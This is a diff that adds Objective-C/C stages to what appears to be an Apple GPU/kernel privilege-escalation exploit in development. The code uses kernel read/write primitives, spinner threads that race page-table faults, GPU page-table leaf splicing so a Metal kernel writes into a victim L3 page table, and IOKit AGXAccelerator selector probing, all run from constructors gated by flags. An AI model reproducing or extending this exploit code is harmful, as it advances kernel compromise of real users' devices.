+                                uint32_t rd = (uint32_t)(fw[1] & 0xffffffff), wx = (uint32_t)(fw[1] >> 32);
+                                if (rd == 0 && wx == 0) { X = vg; XPA = pa; }
+                            }
+                            PLog(@"F86 v77 scanned=%d top=%#llx", scanned, top);
+                        }
+                        PLog(@"F86 v76 X=%#llx XPA=%#llx", X, XPA);
+                        if (X) {
+                            // detach X from whatever single slot holds it
+                            for (int i = 0; i < 5; ++i) {
+                                uint64_t h = 0; RawRead(pb + hoff[i], &h, 8);
+                                if (h == X) {
+                                    int z = krw_kzero64(pb + hoff[i]);
+                                    uint64_t h2 = 0; RawRead(pb + hoff[i], &h2, 8);
+                                    PLog(@"F86 v76 detach off=%#llx z=%d h2=%#llx", hoff[i], z, h2);
+                                }
+                            }
+                            // find a run of fresh empty L3 entries
+                            static uint64_t tbl[512];
+                            int e0 = -1;
+                            if (RawRead(vpa[0] + delta, tbl, sizeof tbl)) {
+                                for (int i = 8; i < 400; ++i) {
+                                    if (tbl[i] == 0 && tbl[i+1] == 0 && tbl[i+2] == 0 && tbl[i+3] == 0) { e0 = i; break; }
+                                }
+                            }
+                            PLog(@"F86 v76 e0=%d", e0);
+                            int hits = 0;
+                            for (int round = 0; round < 4 && !hits && e0 > 0; ++round) {
+                                // use fresh empty entries each round
+                                static uint64_t t3[512];
+                                int fe = -1;
+                                if (RawRead(vpa[0] + delta, t3, sizeof t3))
+                                    for (int i = 8; i < 500; ++i) if (t3[i] == 0) { fe = i; break; }
+                                if (fe < 0) break;
+                                g_f86sp_base = base;
+                                g_f86sp_next = 8;
+                                g_f86sp_end = 480;
+                                g_f86sp_run = 1;
+                                pthread_t sp; pthread_create(&sp, NULL, F86SpinWorker, NULL);
+                                // kmax the slot to X; spinner faults continuously
+                                int sok = krw_kmax64(pb + 0x38, X);
+                                uint64_t s1 = 0; RawRead(pb + 0x38, &s1, 8);
+                                int done = g_f86sp_next;
+                                g_f86sp_run = 0;
+                                pthread_join(sp, NULL);
+                                PLog(@"F86 v76 round=%d sok=%d faults=%d s1=%#llx", round, sok, done, s1);
+                                // after spinner stops, if slot holds X, fault immediately
+                                if (s1 == X) {
+                                    volatile uint64_t *fv = (volatile uint64_t *)(base + (uint64_t)fe * 16384ULL);
+                                    volatile int faulted = 0;
+                                    if (sigsetjmp(g_f86jb, 1) == 0) {
+                                        g_f86jb_ok = 1; fv[0] = 0x7777; g_f86jb_ok = 0; faulted = 1;
+                                    } else { g_f86jb_ok = 0; faulted = -1; }
+                                    uint64_t pte = 0; RawRead(vpa[0] + delta + (uint64_t)fe * 8, &pte, 8);
+                                    PLog(@"F86 v76 post-fault fe=%d fault=%d pte=%016llx got=%#llx wantPA=%#llx HIT=%d",
+                                         fe, (int)faulted, pte, pte & tableMask, XPA, (pte & tableMask) == XPA);
+                                    if ((pte & tableMask) == XPA) { hits = 1; break; }
+                                }
+                                // scan L3 for any entry pointing at XPA (spinner faults during kmax)
+                                static uint64_t tbl2[512];
+                                if (RawRead(vpa[0] + delta, tbl2, sizeof tbl2)) {
+                                    for (int i = 1; i < 512; ++i) {
+                                        uint64_t e = tbl2[i];
+                                        if ((e & 3) == 3 && (e & tableMask) == XPA) {
+                                            volatile uint64_t *fv = (volatile uint64_t *)(base + (uint64_t)i * 16384ULL);
+                                            uint64_t v0 = 0;
+                                            if (sigsetjmp(g_f86jb, 1) == 0) { g_f86jb_ok = 1; v0 = fv[0]; g_f86jb_ok = 0; }
+                                            else { g_f86jb_ok = 0; }
+                                            PLog(@"F86 v76 HIT eidx=%d pte=%016llx v0=%016llx", i, e, v0);
+                                            hits = 1;
+                                        }
+                                    }
+                                }
+                                if (hits) break;
+                                // reset slot to 0 and retry: need to clear refilled value first
+                                krw_kzero64(pb + 0x38);
+                            }
+                            PLog(@"F86 v76 done hits=%d", hits);
+                            krw_transport_quiesce(5000);
+                            PLog(@"F86 v76 quiesce done");
+                        }
+                    }
+                    PLog(@"F86 done");
+                    UATWriteReport(@"stage3_unpin32.log");
+                    exit(0);
+                }
+                PLog(@"F86 done");
+                UATWriteReport(@"stage3_unpin32.log");
+                exit(0);
+            }
+            // ---- F84: fresh 1MB MTLBuffer B. Warm up page 0 only (forces IOGPU
+            // to materialise the GVA mapping after unpin cleared root[16]).
+            // Page 1 is never translated -> no GMMU TLB entry. Splice page 1's
+            // leaf PTE to the victim L3 page (type=20), GPU-write marker at
+            // page1+8000 (victim entry 1000), read back, restore. ----
+            uint64_t selfPte = (pte0 & 0xffff000000000fffULL) |
+                               (vpa[0] & 0x0000ffffffffc000ULL) | 3ULL;
+            id<MTLBuffer> B = [dev newBufferWithLength:(1u<<20) options:MTLResourceStorageModeShared];
+            uint64_t bgva = B ? (uint64_t)B.gpuAddress : 0;
+            PLog(@"F84 selfPte=%016llx vpa0=%#llx B_gva=%#llx", selfPte, vpa[0], bgva);
+            uint64_t TTBAT3 = 0;
+            BOOL okT = RawRead(0xfffffe000b80ec48ULL + slide, &TTBAT3, 8);
+            PLog(@"F84 TTBAT=%#llx ok=%d", TTBAT3, okT);
+            const uint64_t MARK = 0x4142434445464748ULL;
+            NSString *srcW = @"#include <metal_stdlib>\nusing namespace metal;\n"
+              "kernel void w(device ulong* o[[buffer(0)]], constant ulong &v[[buffer(1)]], constant uint &ix[[buffer(2)]], uint g[[thread_position_in_grid]]){ if(g==0) o[ix] = v; }\n";
+            NSError *errW = nil;
+            id<MTLLibrary> libW = [dev newLibraryWithSource:srcW options:nil error:&errW];
+            id<MTLComputePipelineState> psoW = libW ? [dev newComputePipelineStateWithFunction:[libW newFunctionWithName:@"w"] error:&errW] : nil;
+            PLog(@"F84 psoW=%p err=%s", psoW, errW ? errW.localizedDescription.UTF8String : "-");
+            if (psoW && B) {
+                uint64_t ONE = 1; uint32_t IX0 = 0;
+                id<MTLCommandBuffer> cb = [q commandBuffer];
+                id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                [en setComputePipelineState:psoW];
+                [en setBuffer:B offset:0 atIndex:0];
+                [en setBytes:&ONE length:8 atIndex:1];
+                [en setBytes:&IX0 length:4 atIndex:2];
+                [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                [en endEncoding];
+                [cb commit]; [cb waitUntilCompleted];
+                PLog(@"F84 warmup commit status=%ld", (long)cb.status);
+            }
+            RawRead(0xfffffe000b80ec48ULL + slide, &TTBAT3, 8);
+            PLog(@"F84 TTBAT2=%#llx", TTBAT3);
+            const uint32_t IDX_T = 3048;   // page1 offset 8000 -> victim entry 1000
+            int gpuWrote = 0, restored = 0, nsl = 0;
+            for (int sl = 4; sl < 64 && !gpuWrote; ++sl) {
+                uint64_t d0 = 0;
+                BOOL okd = RawRead(TTBAT3 + (uint64_t)sl * 16, &d0, 8);
+                if (!okd || !(d0 & 1)) continue;
+                nsl++;
+                uint64_t root = d0 & 0x3FFFFFFC000ULL;
+                if (nsl <= 12) PLog(@"F84 sl=%d d0=%016llx root=%#llx", sl, d0, root);
+                if (!root || root >= guard) continue;
+                uint64_t bl0=(bgva>>36)&0x7ff, bl1=(bgva>>25)&0x7ff, bl2=(bgva>>14)&0x7ff;
+                uint64_t be0=0, be1=0, be2=0;
+                RawRead(root + delta + bl0*8ULL, &be0, 8);
+                if (nsl <= 12) PLog(@"F84 sl=%d be0=%016llx l0=%llu", sl, be0, bl0);
+                uint64_t p1 = be0 & tm;
+                if ((be0&3)!=3 || !p1 || p1>=guard) continue;
+                RawRead(p1 + delta + bl1*8ULL, &be1, 8);
+                if (nsl <= 12) PLog(@"F84 sl=%d be1=%016llx l1=%llu", sl, be1, bl1);
+                uint64_t p2 = be1 & tm;
+                if ((be1&3)!=3 || !p2 || p2>=guard) continue;
+                RawRead(p2 + delta + bl2*8ULL, &be2, 8);
+                if (nsl <= 12) PLog(@"F84 sl=%d be2=%016llx l2=%llu", sl, be2, bl2);
+                if ((be2&3)!=3) continue;
+                uint64_t l3pn = p2 >> 14;
+                uint64_t l3fte = 0xfffffdf000000000ULL + (l3pn - 0x4001293ULL) * 16ULL;
+                uint64_t l3w[2]; memset(l3w, 0, sizeof l3w);
+                RawRead(l3fte, l3w, 16);
+                unsigned l3type = (unsigned)((l3w[0] >> 16) & 0xff);
+                unsigned l3rd = (unsigned)(l3w[1] & 0xffffffff), l3wx = (unsigned)((l3w[1] >> 32) & 0xffffffff);
+                uint64_t p1fte = 0xfffffdf000000000ULL + ((p1 >> 14) - 0x4001293ULL) * 16ULL;
+                uint64_t p1w[2]; memset(p1w, 0, sizeof p1w);
+                RawRead(p1fte, p1w, 16);
+                PLog(@"F84 slot=%d root=%#llx be0=%016llx be1=%016llx be2=%016llx p2=%#llx l3type=%u rd=%u wx=%u p1type=%u",
+                     sl, root, be0, be1, be2, p2, l3type, l3rd, l3wx,
+                     (unsigned)((p1w[0] >> 16) & 0xff));
+                if (l3type != 11 && !(l3type == 24 && getenv("F84_ALLOW24") != NULL)) continue;
+                uint64_t l2b = ((bgva + 16384ULL) >> 14) & 0x7ff;
+                uint64_t be2b = 0;
+                RawRead(p2 + delta + l2b*8ULL, &be2b, 8);
+                PLog(@"F84 slot=%d l2b=%llu be2b=%016llx", sl, l2b, be2b);
+                uint64_t newLeaf = (be2 & ~0x0000FFFFFFC000ULL) | (vpa[0] & 0x0000FFFFFFC000ULL);
+                int wh = krw_kwrite64_observed(p2 + delta + l2b*8ULL, newLeaf);
+                uint64_t bchk = 0; RawRead(p2 + delta + l2b*8ULL, &bchk, 8);
+                PLog(@"F84 slot=%d wh=%d newLeaf=%016llx chk=%016llx", sl, wh, newLeaf, bchk);
+                if (bchk != newLeaf) continue;
+                if (psoW && B) {
+                    uint64_t MV = MARK; uint32_t IXT = IDX_T;
+                    id<MTLCommandBuffer> cb = [q commandBuffer];
+                    id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                    [en setComputePipelineState:psoW];
+                    [en setBuffer:B offset:0 atIndex:0];
+                    [en setBytes:&MV length:8 atIndex:1];
+                    [en setBytes:&IXT length:4 atIndex:2];
+                    [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                    [en endEncoding];
+                    [cb commit]; [cb waitUntilCompleted];
+                    PLog(@"F84 slot=%d GPU commit status=%ld", sl, (long)cb.status);
+                }
+                usleep(2000);
+                uint64_t e1000 = 0;
+                RawRead(vpa[0] + delta + 1000ULL*8ULL, &e1000, 8);
+                PLog(@"F84 slot=%d entry1000_after=%016llx (mark %016llx)", sl, e1000, MARK);
+                if (e1000 == MARK) {
+                    gpuWrote = 1;
+                    if (psoW && B) {
+                        uint64_t ZERO = 0; uint32_t IXT = IDX_T;
+                        id<MTLCommandBuffer> cb = [q commandBuffer];
+                        id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                        [en setComputePipelineState:psoW];
+                        [en setBuffer:B offset:0 atIndex:0];
+                        [en setBytes:&ZERO length:8 atIndex:1];
+                        [en setBytes:&IXT length:4 atIndex:2];
+                        [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                        [en endEncoding];
+                        [cb commit]; [cb waitUntilCompleted];
+                    }
+                    usleep(2000);
+                    uint64_t e1000b = 0;
+                    RawRead(vpa[0] + delta + 1000ULL*8ULL, &e1000b, 8);
+                    PLog(@"F84 restore entry1000=%016llx", e1000b);
+                    restored = (e1000b == 0);
+                }
+                krw_kwrite64_observed(p2 + delta + l2b*8ULL, be2b);
+                uint64_t bchk2 = 0; RawRead(p2 + delta + l2b*8ULL, &bchk2, 8);
+                PLog(@"F84 slot=%d leafRestored=%016llx ok=%d", sl, bchk2, bchk2 == be2b);
+            }
+            PLog(@"F84 RESULT gpuWrote=%d restored=%d nsl=%d", gpuWrote, restored, nsl);
+            FTE29("post");
+            PLog(@"FORGE29 done");
+            PLog(@"STAGE3_UNPIN32 done");
+            UATWriteReport(@"stage3_unpin32.log");
+            exit(0);
+        }
+    });
+}
+__attribute__((constructor(138)))
+static void Stage3Unpin32Ctor(void){ Stage3Unpin32Entry(); }
+
+
+// ============================================================================
+// SEL11_ABI: retry sel 11 with the corrected ABI (scalarIn {rid, mode} +
+// scalarOut=1, outStructSize=0) per rowanwang67 2026-12-31 real-device report.
+// ============================================================================
+static void Sel11AbiEntry(void)
+{
+    int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
+    BOOL hit = NO;
+    for (int i = 1; i < argc; ++i)
+        if (strcmp(argv[i], "--sel11-abi") == 0) hit = YES;
+    if (!hit && getenv("SEL11_ABI") != NULL) hit = YES;
+    if (!hit) return;
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"SEL11_ABI begin pid=%d", getpid());
+            UATWriteReport(@"sel11_abi.log");
+            io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                                                           IOServiceMatching("AGXAccelerator"));
+            io_connect_t conn = 0;
+            kern_return_t kr = svc ? IOServiceOpen(svc, mach_task_self(), 1, &conn) : -1;
+            PLog(@"IOServiceOpen ct=1 kr=0x%x conn=%u", kr, conn);
+            if (kr != KERN_SUCCESS || !conn) exit(1);
+            uint8_t rIn[0x100] = {0};
+            const uint8_t bb[] = {0x00,0,0,0,0,0,0,0, 1,0,1,0,1,0,0,0, 1,1,0,1,0x30,0x04};
+            memcpy(rIn, bb, sizeof(bb));
+            uint64_t sz = 0x40000;
+            *(uint64_t*)(rIn+0x20) = 0x2000000000ULL;
+            *(uint64_t*)(rIn+0x28) = sz;
+            *(uint64_t*)(rIn+0x38) = sz; *(uint64_t*)(rIn+0x40) = sz; *(uint64_t*)(rIn+0x48) = sz;
+            uint8_t rOut[0x200] = {0}; size_t os = 0x200;
+            kern_return_t kr8 = IOConnectCallMethod(conn, 8, NULL, 0, rIn, 0x100, NULL, NULL, rOut, &os);
+            uint64_t gva = *(uint64_t*)rOut, cpu = *(uint64_t*)(rOut+8);
+            uint32_t rid = *(uint32_t*)(rOut+0x24);
+            PLog(@"sel8 kr=0x%x gva=%#llx cpu=%#llx rid=%u", kr8, gva, cpu, rid);
+            if (!rid) exit(2);
+            for (uint64_t mode = 1; mode <= 6; ++mode) {
+                uint64_t si[2] = {rid, mode};
+                uint64_t so = 0; size_t soCnt = 1;
+                kern_return_t k11 = IOConnectCallMethod(conn, 11, si, 2, NULL, 0,
+                                                        &so, &soCnt, NULL, NULL);
+                PLog(@"sel11 scalarIn{rid,%llu} scalarOut1: kr=0x%x out=%llu cnt=%zu%s",
+                     (unsigned long long)mode, k11, (unsigned long long)so, soCnt,
+                     (k11 == KERN_SUCCESS) ? "  <== ACCEPTED" : "");
+            }
+            uint32_t sIn8[2] = {rid, 5};
+            uint64_t so2 = 0; size_t soCnt2 = 1;
+            kern_return_t k11b = IOConnectCallMethod(conn, 11, NULL, 0, sIn8, 8,
+                                                     &so2, &soCnt2, NULL, NULL);
+            PLog(@"sel11 structIn8{rid,5} scalarOut1: kr=0x%x out=%llu cnt=%zu",
+                 k11b, (unsigned long long)so2, soCnt2);
+            PLog(@"SEL11_ABI done");
+            exit(0);
+        }
+    });
+}
+__attribute__((constructor(139)))
+static void Sel11AbiCtor(void){ Sel11AbiEntry(); }
